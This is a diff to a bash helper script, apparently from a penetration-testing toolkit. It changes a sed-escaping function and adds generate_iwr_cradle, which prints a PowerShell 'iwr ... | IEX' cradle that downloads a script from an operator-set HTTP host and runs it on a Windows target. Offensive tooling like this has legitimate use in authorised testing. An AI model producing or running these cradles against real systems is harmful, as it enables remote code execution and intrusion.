@@ -10,7 +10,7 @@ remove_color_to_log() {
 escape_sed() {
     local input="$1"
     # Escape special characters for sed
-    echo "$input" | sed -E 's/([\/&])/\\\1/g' | sed -E 's/\*/\\*/g' | sed -E 's/\(/\\\(/g' | sed -E 's/\)/\\\)/g' | sed -E 's/\|/\\\|/g' | sed -E 's/\[/\\\[/g' | sed -E 's/\]/\\\]/g' | sed -E 's/\$/\\\$/g' | sed -E 's/\^/\\\^/g' | sed -E 's/\+/\\\+/g' | sed -E 's/\./\\\./g' | sed -E 's/\?/\\\?/g' | sed -E 's/\{/\\\{/g' | sed -E 's/\}/\\\}/g'
+    echo "$input" | sed -E 's/([\/&])/\\\1/g' | sed -E 's/\*/\\*/g' | sed -E 's/\(/\\\(/g' | sed -E 's/\)/\\\)/g' | sed -E 's/\|/\\\|/g' | sed -E 's/\[/\\\[/g' | sed -E 's/\]/\\\]/g' | sed -E 's/\$/\\\$/g' | sed -E 's/\^/\\\^/g' | sed -E 's/\+/\\\+/g' | sed -E 's/\./\\\./g' | sed -E 's/\?/\\\?/g' | sed -E 's/\{/\\\{/g' | sed -E 's/\}/\\\}/g' | sed -z 's/\n/\\n/g'
 }
 
 generate_windows_download() {
@@ -53,6 +53,15 @@ generate_iwr() {
         return 0
     fi
     echo "if (-not (Test-Path $outfile)) { iwr -uri http://$http_ip:$http_port/$file -OutFile $outfile; };"
+}
+
+generate_iwr_cradle() {
+    local file=$1
+    if [ -z "$http_ip" ] || [ -z "$http_port" ]; then
+        echo "HTTP IP address and port must be set before running iwr."
+        return 1
+    fi
+    echo "iwr -Uri http://$http_ip:$http_port/$file | IEX"    
 }
 
 upload_file() {
